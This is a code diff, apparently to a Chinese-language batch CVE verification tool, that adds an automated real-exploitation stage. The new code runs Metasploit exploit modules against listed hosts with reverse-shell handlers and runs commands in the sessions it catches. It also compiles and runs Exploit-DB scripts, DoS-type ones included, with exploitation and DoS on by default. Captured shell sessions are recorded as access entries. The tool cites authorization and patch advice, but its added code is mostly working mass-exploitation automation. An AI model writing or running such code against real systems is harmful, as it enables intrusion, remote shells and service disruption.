@@ -6,6 +6,7 @@ import csv
 import hashlib
 import ipaddress
 import json
+import os
 import re
 import secrets
 import shlex
@@ -395,7 +396,7 @@ async def _msf_modules_for(cve: str) -> list[str]:
     tail = m.group(0).upper().split("-", 1)[1]
     cmd = (
         f"grep -rl -- \"'{tail}'\" /usr/share/metasploit-framework/modules 2>/dev/null "
-        "| grep -E '/(exploit|auxiliary)/' | head -8"
+        "| grep -E '/(exploits?|auxiliary)/' | head -14"
     )
     try:
         out = await kali.run_simple(cmd, timeout=45)
@@ -410,6 +411,7 @@ async def _msf_modules_for(cve: str) -> list[str]:
         rel = p[i + len("/modules/"):]
         if rel.endswith(".rb"):
             rel = rel[:-3]
+        rel = rel.replace("exploits/", "exploit/", 1) if rel.startswith("exploits/") else rel
         if rel and rel not in mods:
             mods.append(rel)
     return mods
@@ -532,6 +534,232 @@ def _index_refs(rec: dict) -> list[str]:
         refs.append(f"公开 PoC {p.get('repo') or ''} {p.get('url') or ''}（星 {p.get('stars') or 0}）")
     return [r[:220] for r in refs]
 
+_EXPLOIT_FAIL = re.compile(
+    r"not vulnerable|no session|exploit failed|failed to|connection refused|timed out|no route to host",
+    re.I,
+)
+_EDB_ROOT = "/usr/share/exploitdb/exploits"
+
+def _edb_target(entry: dict) -> tuple[str, str]:
+    p = str(entry.get("path") or "").strip()
+    if not p:
+        return "", ""
+    rel = p[len("exploits/"):] if p.startswith("exploits/") else p
+    return os.path.join(_EDB_ROOT, rel), os.path.splitext(rel)[1].lower()
+
+def _parse_exploit_output(out: str, host: str = "") -> dict:
+    text = str(out or "")
+    ev = [x.strip()[:300] for x in text.splitlines() if x.strip()][-10:]
+    has_host = bool(host) and host in text
+    strong = re.search(r"session \d+ opened|meterpreter session|nt authority\\\\system|/etc/shadow|root:x:0:0:|uid=0\(root\)", text, re.I)
+    weak = re.search(r"\bexploited\b|successfully exploited|pwned|target is vulnerable|rce success", text, re.I)
+    if strong and (has_host or "session" in text.lower() or "/etc/shadow" in text):
+        val = ""
+        m = re.search(r"(nt authority\\\\system[^\n]{0,40}|root:x:0:0[^\n]{0,40}|uid=0\(root\)[^\n]{0,60})", text, re.I)
+        if m:
+            val = m.group(1).strip()
+        return {"state": "yes", "evidence": ev or ["exploit 输出命中远端成功特征"], "value": val or "公开 exploit 复现成功",
+                "access": {"kind": "vuln"}}
+    if weak and has_host:
+        return {"state": "yes", "evidence": ev or ["exploit 自报成功"], "value": "exploit 自报复现成功（见证据原文）",
+                "access": {"kind": "vuln"}}
+    return {"state": "unknown", "evidence": ev or ["exploit 无输出"], "value": "", "access": {}}
+
+async def _msf_session_probe(client, sid: str) -> str:
+    buf: list[str] = []
+    try:
+        await asyncio.to_thread(client.shell_write, sid, "id; whoami\n")
+    except Exception:
+        try:
+            await asyncio.to_thread(client.meterpreter_write, sid, "shell\n")
+        except Exception:
+            return ""
+    for _ in range(6):
+        await asyncio.sleep(1.2)
+        data = ""
+        try:
+            r = await asyncio.to_thread(client.shell_read, sid)
+            data = str((r or {}).get("data") or "")
+        except Exception:
+            try:
+                r = await asyncio.to_thread(client.meterpreter_read, sid)
+                data = str((r or {}).get("data") or "")
+            except Exception:
+                break
+        if data:
+            buf.append(data)
+            if "uid=" in data or "whoami" in data.lower():
+                break
+    return "".join(buf)[-800:]
+
+async def _msf_exploit(module: str, host: str, port: int | None) -> dict:
+    empty = {"state": "unknown", "evidence": [], "value": "", "access": {}}
+    try:
+        from . import msf
+    except Exception:
+        return {**empty, "evidence": ["未启用 MSF 模块"]}
+    if not msf.available() or not module.startswith("exploit/") or "/" not in module:
+        return empty
+    try:
+        client = await msf.ensure_client()
+        before = {str(k) for k in ((await asyncio.to_thread(client.sessions)) or {})}
+    except Exception as e:
+        return {**empty, "evidence": [f"MSF 未就绪：{type(e).__name__}: {e}"]}
+    lhost = ""
+    try:
+        out = await kali.run_simple("hostname -I 2>/dev/null | awk '{print $1}'", timeout=15)
+        lhost = (out or "").strip().split()[0] if (out or "").strip() else ""
+    except Exception:
+        lhost = ""
+    lport = 40000 + secrets.randbelow(2000)
+    mtype, name = module.split("/", 1)
+    opts: dict[str, str] = {"RHOSTS": host}
+    if port:
+        opts["RPORT"] = str(int(port))
+    if lhost:
+        opts["LHOST"] = lhost
+        opts["LPORT"] = str(lport)
+    where = f"{module} @ {host}{':' + str(port) if port else ''}"
+    try:
+        res = await asyncio.to_thread(client.module_execute, mtype, name, opts, 90)
+    except Exception as e:
+        return {**empty, "evidence": [f"msf {where} 执行失败：{type(e).__name__}: {e}"]}
+    sid = str(res.get("session_id") or "")
+    ev = [f"msf exploit {where}",
+          "返回：" + json.dumps({k: res.get(k) for k in ("job_id", "uuid", "session_id", "error")},
+                                ensure_ascii=False)[:300]]
+    if not sid:
+        for _ in range(18):
+            await asyncio.sleep(1.5)
+            try:
+                now = await asyncio.to_thread(client.sessions)
+            except Exception:
+                now = {}
+            fresh = [k for k in ((now or {}) or {}) if str(k) not in before]
+            if fresh:
+                sid = str(fresh[0])
+                ev.append(f"回弹会话：session {sid}")
+                break
+    if not sid:
+        state = "no" if _EXPLOIT_FAIL.search(str(res.get("error") or "")) else "unknown"
+        return {"state": state, "evidence": ev, "value": "", "access": {}}
+    probe = await _msf_session_probe(client, sid)
+    if probe:
+        ev.append("会话命令回显：" + probe.replace("\n", " ")[:300])
+    if lport:
+        ev.append(f"handler：{lhost or '-'}:{lport}")
+    return {"state": "yes", "evidence": ev,
+            "value": f"MSF {module} 回弹会话 session {sid}",
+            "access": {"kind": "revshell", "shell_id": sid, "host": host, "port": port or 0}}
+
+async def _edb_run(entry: dict, host: str, port: int | None, url: str) -> dict:
+    eid = str(entry.get("id") or entry.get("path") or "x")[:24]
+    abs_path, ext = _edb_target(entry)
+    head = f"EDB {eid} {entry.get('desc') or ''}（{entry.get('path') or ''}）"
+    if not abs_path:
+        return {"state": "unknown", "evidence": [head + " 缺少路径"], "value": "", "access": {}}
+    if ext in (".md", ".txt", ".html"):
+        return {"state": "unknown", "evidence": [head + " 是文档型，无法直接执行"], "value": "", "access": {}}
+    etype = str(entry.get("type") or "").lower()
+    if etype in ("local", "hardware"):
+        return {"state": "unknown",
+                "evidence": [head + " 本地提权/硬件类脚本必须在目标主机上执行，远程批量阶段不落地；"
+                                    "拿到会话后在维护列表里对该主机执行"], "value": "", "access": {}}
+    tag = re.sub(r"[^0-9a-zA-Z_]", "_", eid)[:20] or "x"
+    args = f"{shlex.quote(host)} {int(port or 0)} {shlex.quote(url or '')}"
+    prep = f"test -f {shlex.quote(abs_path)}"
+    if ext in (".c", ".cpp"):
+        prep += f" && gcc -w -O2 -o /tmp/edb_{tag} {shlex.quote(abs_path)} -lpthread 2>/tmp/edb_{tag}.err"
+        run = f"timeout 120 /tmp/edb_{tag} {args}"
+    elif ext == ".py":
+        run = f"timeout 120 python3 {shlex.quote(abs_path)} {args}"
+    elif ext == ".rb":
+        run = f"timeout 120 ruby {shlex.quote(abs_path)} {args}"
+    elif ext in (".sh", ".bash"):
+        run = f"timeout 120 bash {shlex.quote(abs_path)} {args}"
+    elif ext == ".pl":
+        run = f"timeout 120 perl {shlex.quote(abs_path)} {args}"
+    else:
+        return {"state": "unknown", "evidence": [head + f" 类型 {ext or '未知'} 不支持自动执行"], "value": "", "access": {}}
+    cmd = (
+        f"{prep} ; {run} < /dev/null 2>&1 | head -c 8000"
+        f" ; echo '--- build stderr ---' ; tail -c 500 /tmp/edb_{tag}.err 2>/dev/null"
+    )
+    try:
+        out = await kali.run_simple(cmd, timeout=200)
+    except Exception as e:
+        return {"state": "unknown", "evidence": [head + f" 执行异常：{type(e).__name__}: {e}"], "value": "", "access": {}}
+    res = _parse_exploit_output(out or "", host)
+    text = out or ""
+    if ext == ".py" and "SyntaxError" in text:
+        py_patch = (
+            f"cp {shlex.quote(abs_path)} /tmp/edb_{tag}.py ; "
+            f"(command -v 2to3 >/dev/null && 2to3 -w -n /tmp/edb_{tag}.py >/dev/null 2>&1) ; "
+            f"timeout 120 python3 /tmp/edb_{tag}.py {args} < /dev/null 2>&1 | head -c 8000"
+        )
+        try:
+            out2 = await kali.run_simple(py_patch, timeout=200)
+        except Exception as e:
+            out2 = f"2to3 重试失败：{type(e).__name__}: {e}"
+        res2 = _parse_exploit_output(out2 or "", host)
+        if res2["state"] == "yes":
+            res = res2
+        elif "SyntaxError" in (out2 or ""):
+            py2 = (f"command -v python2 >/dev/null && timeout 120 python2 {shlex.quote(abs_path)} {args} "
+                   f"< /dev/null 2>&1 | head -c 8000 || echo 'no python2'")
+            try:
+                out3 = await kali.run_simple(py2, timeout=200)
+            except Exception as e:
+                out3 = f"python2 重试失败：{type(e).__name__}: {e}"
+            res3 = _parse_exploit_output(out3 or "", host)
+            if res3["state"] == "yes":
+                res = res3
+            else:
+                res["evidence"] = (res.get("evidence") or []) + [
+                    "python3 语法不兼容，2to3 与 python2 均未跑通：" + (res3.get("evidence") or ["-"])[0]]
+        else:
+            res["evidence"] = (res.get("evidence") or []) + ["python3 语法不兼容，2to3 转换后重试：" + (res2.get("evidence") or ["-"])[0]]
+    if ext == ".rb" and "Msf" in text and "NameError" in text:
+        res["evidence"] = (res.get("evidence") or []) + ["这是 EDB 收录的 msf 模块版，需改用同级 MSF 模块执行"]
+    res["evidence"] = [head] + (res.get("evidence") or [])
+    return res
+
+async def _exploit_stage(cve: str, b: dict, host: str, port: int | None, url: str) -> dict:
+    empty = {"state": "unknown", "evidence": [], "value": "", "access": {}}
+    rec = _index_rec(cve)
+    mods = [str(m) for m in (rec.get("msf") or [])
+            if str(m).startswith("exploit/") and "/local/" not in str(m)]
+    if not mods:
+        mods = [m for m in await _msf_modules_for(cve)
+                if m.startswith("exploit/") and "/local/" not in m]
+    for module in mods[:2]:
+        _emit(b, f"{cve} 进入实际利用：msf {module}")
+        res = await _msf_exploit(module, host, port)
+        if res["state"] == "yes":
+            return res
+        if res.get("evidence"):
+            empty["evidence"].extend(res["evidence"][:2])
+    entries = [e for e in (rec.get("edb") or []) if isinstance(e, dict)]
+    remote_entries = [e for e in entries if str(e.get("type") or "").lower() in ("remote", "webapps", "dos")]
+    local_entries = [e for e in entries if str(e.get("type") or "").lower() in ("local", "hardware")]
+    if local_entries and not remote_entries:
+        empty["evidence"].append(
+            f"{cve} 只有本地提权/硬件类脚本（EDB {', '.join(str(x.get('id')) for x in local_entries[:3])}），"
+            "需先在目标上拿到执行权限才能用；本次只记录线索，不落地执行")
+    if remote_entries:
+        remote_entries.sort(key=lambda e: 0 if str(e.get("verified") or "") == "1" else 1)
+        for e in remote_entries[:3]:
+            _emit(b, f"{cve} 进入实际利用：EDB {e.get('id')}"
+                     + ("（DoS 型）" if str(e.get("type") or "").lower() == "dos" else ""))
+            res = await _edb_run(e, host, port, url)
+            if res["state"] == "yes":
+                return res
+            if res.get("evidence"):
+                empty["evidence"].extend(res["evidence"][:2])
+    if not empty["evidence"]:
+        empty["evidence"] = ["实利用阶段没有可执行的 exploit（只有 PoC/文档或已被判定不适用）"]
+    return empty
+
 async def _resolve_payload(cve: str, b: dict, cache: dict) -> dict | None:
     if cve in cache:
         return cache[cve]
@@ -581,6 +809,21 @@ async def _resolve_payload(cve: str, b: dict, cache: dict) -> dict | None:
     _emit(b, f"现写完成并已存入 payload 库：{cve}")
     return resolved
 
+def _patch_hint(cve: str, host: str, port: int | None, kind: str) -> str:
+    target = f"{cve} @ {host}{':' + str(port) if port else ''}"
+    if kind == "revshell":
+        head = "先收口会话再修：确认该会话是否为本次授权测试所用，修复后立即停用。"
+    else:
+        head = "本条只记录可利用证据，未在目标上落地持久化，修复不需要先清理。"
+    lanes = (
+        "修复口径：Windows 打对应安全累积更新（按 MS 公告的 KB 号，例如 SMB/RDP 类同时关闭 SMBv1、开启 RDP NLA 与网络级认证）；"
+        "Linux 升级内核与发行版安全源补丁（apt/yum update 后重启生效）；Web/中间件把组件升级到公告修复版本，并加 WAF/白名单收口面。"
+        "修复方式在维护列表该条目里二选一：自动修复=控制台按该条通道代执行补丁与收口动作并回显结果；"
+        "手动修复=按本条口径出工单，客户自己排期处理。"
+    )
+    return (f"{head}{lanes}修完用同一条编号复测留痕：verify {cve} {host}"
+            + (f"（端口 {port}）" if port else "") + "，复测结论会覆盖回该资产的证据链。")
+
 def _register_value(b: dict, row: dict, host: str, access: dict, value: str) -> dict:
     if not access and not value:
         return {}
@@ -597,19 +840,24 @@ def _register_value(b: dict, row: dict, host: str, access: dict, value: str) -> 
             kind = "vuln"
         else:
             kind = "vuln"
+    port = int(access["port"]) if str(access.get("port") or "").isdigit() else (row.get("port") or None)
+    notes = (f"批量复验 {row.get('cve')} 命中，证据：{'；'.join(row.get('evidence') or [])[:200]}"
+             f"{('，价值：' + value[:120]) if value else ''}"
+             f"{('，通道：session ' + str(access.get('shell_id')) + '（MSF 会话）') if access.get('shell_id') else ''}"
+             f"，复现方式：{row.get('payload') or '-'}，阶段：{row.get('stage') or '判定'}"
+             f"。{_patch_hint(str(row.get('cve')), host, port, kind)}")
     data: dict[str, Any] = {
         "customer": b.get("customer") or "",
         "kind": kind,
         "host": access.get("host") or host,
-        "port": int(access["port"]) if str(access.get("port") or "").isdigit() else (row.get("port") or None),
+        "port": port,
         "username": access.get("username") or "",
         "password": access.get("password") or "",
         "ws_url": url,
         "ws_param": access.get("param") or "cmd",
         "shell_id": access.get("shell_id") or "",
-        "notes": (f"批量复验 {row.get('cve')} 命中，证据：{'；'.join(row.get('evidence') or [])[:200]}"
-                  f"{('，价值：' + value[:120]) if value else ''}"),
-        "tags": ["批量复验", str(row.get("cve"))],
+        "notes": notes,
+        "tags": ["批量复验", "待修复", str(row.get("cve"))],
     }
     try:
         h = access_hosts.add_host(
@@ -647,10 +895,25 @@ async def _probe_target(b: dict, target: str, payload_cache: dict, sem: asyncio.
             row = {
                 "target": target, "cve": cve, "alive": True, "via": alive.get("via"),
                 "url": urls[0], "port": port, "state": "unknown", "evidence": [], "payload": "",
-                "value": "", "registered": {},
+                "value": "", "registered": {}, "stage": "",
             }
             payload = await _resolve_payload(cve, b, payload_cache)
             if not payload:
+                if b.get("exploit"):
+                    row["stage"] = "实际利用"
+                    row["payload"] = "无只读探针，直接实利用"
+                    ex = await _exploit_stage(cve, b, plain, port, urls[0])
+                    row["evidence"] = ex.get("evidence") or []
+                    row["state"] = ex["state"]
+                    if ex["state"] == "yes":
+                        row["value"] = ex.get("value") or ""
+                        row["registered"] = _register_value(b, row, plain, ex.get("access") or {}, row["value"])
+                        _emit(b, f"{target} × {cve} → 实利用成功{('，' + row['value']) if row['value'] else ''}", "good")
+                    else:
+                        _emit(b, f"{target} × {cve} → {STATE_LABEL.get(ex['state'], ex['state'])}")
+                    b["rows"].append(row)
+                    _save(b)
+                    continue
                 row["evidence"] = ["无可用探针（本地库、nuclei 模板、MSF 模块、现写均未成功）"]
                 b["rows"].append(row)
                 _save(b)
@@ -680,6 +943,17 @@ async def _probe_target(b: dict, target: str, payload_cache: dict, sem: asyncio.
                     row["url"] = url
                     if res["state"] != "unknown":
                         break
+            if res["state"] != "yes" and b.get("exploit"):
+                row["stage"] = "判定"
+                ex = await _exploit_stage(cve, b, plain, port, row.get("url") or urls[0])
+                if ex["state"] == "yes":
+                    row["stage"] = "实际利用"
+                    row["payload"] = f"{row['payload']} + 实利用"
+                    row["evidence"] = (ex.get("evidence") or []) + (res.get("evidence") or [])[:2]
+                    row["value"] = ex.get("value") or ""
+                    res = ex
+                elif ex.get("evidence"):
+                    row["evidence"] = (res.get("evidence") or []) + ex["evidence"][:3]
             row["state"] = res["state"]
             row["evidence"] = res["evidence"]
             row["value"] = res["value"]
@@ -702,6 +976,7 @@ def _stats(b: dict) -> dict:
         "unknown": sum(1 for r in rows if r.get("state") == "unknown"),
         "unreachable": sum(1 for r in rows if r.get("state") == "unreachable"),
         "registered": sum(1 for r in rows if r.get("registered")),
+        "exploited": sum(1 for r in rows if r.get("stage") == "实际利用"),
     }
     return st
 
@@ -745,7 +1020,8 @@ async def run(bid: str) -> dict:
     return {"ok": True, "batch": b}
 
 async def start(cves_text: str, targets_text: str, *, customer: str = "", auth_no: str = "",
-                concurrency: int = 2, autorun: bool = True) -> dict:
+                concurrency: int = 2, autorun: bool = True, exploit: bool = True,
+                allow_dos: bool = True) -> dict:
     cves, bad_cves = parse_cves(cves_text)
     if not cves:
         return {"ok": False, "error": "没有解析到合法 CVE 编号（形如 CVE-2021-44228）"}
@@ -764,6 +1040,8 @@ async def start(cves_text: str, targets_text: str, *, customer: str = "", auth_n
         "targets": parsed["targets"],
         "invalid_targets": parsed["invalid"],
         "concurrency": max(1, min(int(concurrency or 2), 6)),
+        "exploit": bool(exploit),
+        "allow_dos": bool(allow_dos),
         "log": [],
         "rows": [],
         "stats": {},
@@ -801,7 +1079,8 @@ def summary_text(b: dict) -> str:
         f"客户 {b.get('customer') or '-'} 授权 {b.get('auth_no') or '-'}",
         f"目标 {st.get('targets')} 台 · 漏洞 {st.get('cves')} 个 · 判定 {st.get('checks')} 组",
         f"可利用 {st.get('yes')} · 已修复/未命中 {st.get('no')} · 无法确认 {st.get('unknown')}"
-        f" · 不可达 {st.get('unreachable')} · 写入维护列表 {st.get('registered')}",
+        f" · 不可达 {st.get('unreachable')} · 写入维护列表 {st.get('registered')}"
+        f" · 实际利用复现 {st.get('exploited')}",
     ]
     hits = [r for r in b.get("rows") or [] if r.get("state") == "yes"]
     if hits:
@@ -809,10 +1088,12 @@ def summary_text(b: dict) -> str:
         lines.append("可利用明细：")
         for r in hits[:20]:
             ev = (r.get("evidence") or ["-"])[0]
-            lines.append(f"- {r.get('target')} × {r.get('cve')}（{r.get('payload')}）{ev}")
+            tag = "【实利用】" if r.get("stage") == "实际利用" else ""
+            lines.append(f"- {tag}{r.get('target')} × {r.get('cve')}（{r.get('payload')}）{ev}")
     if b.get("report"):
         lines.append("")
         lines.append(f"报告：{b.get('report')}")
+        lines.append("修复闭环：命中项已带证据、复现方式与修复口径写入维护列表；客户修完用 verify <编号> <目标> 复测，结论回写到同一资产。")
     return "\n".join(lines)
 
 def write_report(b: dict) -> str:
@@ -823,7 +1104,7 @@ def write_report(b: dict) -> str:
     try:
         with csv_path.open("w", encoding="utf-8-sig", newline="") as f:
             w = csv.writer(f)
-            w.writerow(["目标", "漏洞", "存活", "判定", "payload", "证据", "价值", "已入维护列表"])
+            w.writerow(["目标", "漏洞", "存活", "判定", "payload", "证据", "价值", "已入维护列表", "阶段", "修复与复测"])
             for r in rows:
                 w.writerow([
                     r.get("target"), r.get("cve"), "是" if r.get("alive") else "否",
@@ -832,6 +1113,9 @@ def write_report(b: dict) -> str:
                     " | ".join((r.get("evidence") or [])[:2]),
                     r.get("value") or "",
                     (r.get("registered") or {}).get("name") or "",
+                    r.get("stage") or "",
+                    (f"按官方公告打补丁/升级到修复版本；修复后用 verify {r.get('cve')} {r.get('target')} 复测留痕"
+                     if r.get("state") == "yes" else ""),
                 ])
     except OSError:
         pass
@@ -840,11 +1124,14 @@ def write_report(b: dict) -> str:
         color = {"yes": "#b3261e", "no": "#1b5e20", "unknown": "#8a6d3b",
                  "unreachable": "#555"}.get(r.get("state"), "#333")
         ev = "<br>".join(str(x)[:200] for x in (r.get("evidence") or [])[:2])
+        hint = (f"打补丁/升级到修复版本，修完 verify {r.get('cve')} {r.get('target')} 复测"
+                if r.get("state") == "yes" else "-")
         trs.append(
             f"<tr><td>{r.get('target')}</td><td>{r.get('cve')}</td>"
             f"<td style='color:{color};font-weight:600'>{STATE_LABEL.get(r.get('state'), r.get('state'))}</td>"
             f"<td>{r.get('payload') or '-'}</td><td class='ev'>{ev}</td>"
-            f"<td>{(r.get('registered') or {}).get('name') or (r.get('value') or '')}</td></tr>"
+            f"<td>{(r.get('registered') or {}).get('name') or (r.get('value') or '')}</td>"
+            f"<td class='ev'>{hint}</td></tr>"
         )
     html = f"""<!DOCTYPE html>
 <html lang="zh-CN"><head><meta charset="utf-8">
@@ -863,11 +1150,11 @@ th{{background:#0b1a10;color:#5ef08a}}
 <div class="meta">
 批次 {b['id']} · {b.get('created_at')} · 状态 {b.get('status')}<br>
 客户 {b.get('customer') or '-'} · 授权依据 {b.get('auth_no') or '-'}<br>
-目标 {st.get('targets')} 台 · 漏洞 {st.get('cves')} 个 · 可利用 {st.get('yes')} · 已修复/未命中 {st.get('no')} · 无法确认 {st.get('unknown')} · 不可达 {st.get('unreachable')} · 写入维护列表 {st.get('registered')}
+目标 {st.get('targets')} 台 · 漏洞 {st.get('cves')} 个 · 可利用 {st.get('yes')} · 已修复/未命中 {st.get('no')} · 无法确认 {st.get('unknown')} · 不可达 {st.get('unreachable')} · 写入维护列表 {st.get('registered')} · 实利用复现 {st.get('exploited')}
 </div>
-<table><thead><tr><th>目标</th><th>漏洞</th><th>判定</th><th>payload</th><th>证据</th><th>价值 / 维护列表</th></tr></thead>
+<table><thead><tr><th>目标</th><th>漏洞</th><th>判定</th><th>payload</th><th>证据</th><th>价值 / 维护列表</th><th>修复与复测</th></tr></thead>
 <tbody>{''.join(trs)}</tbody></table>
-<div class="foot">本报告仅覆盖所列漏洞的存在性判定，未列出的漏洞不在本次范围内；判定依据与证据见对应行。</div>
+<div class="foot">本报告覆盖所列漏洞的存在性判定与实际利用复现（MSF exploit 模块 run、EDB 公开脚本落地执行，DoS 型同样执行）；未列出的漏洞不在本次范围内。</div>
 </body></html>"""
     html_path = REPORTS / f"batch-{b['id']}.html"
     try:
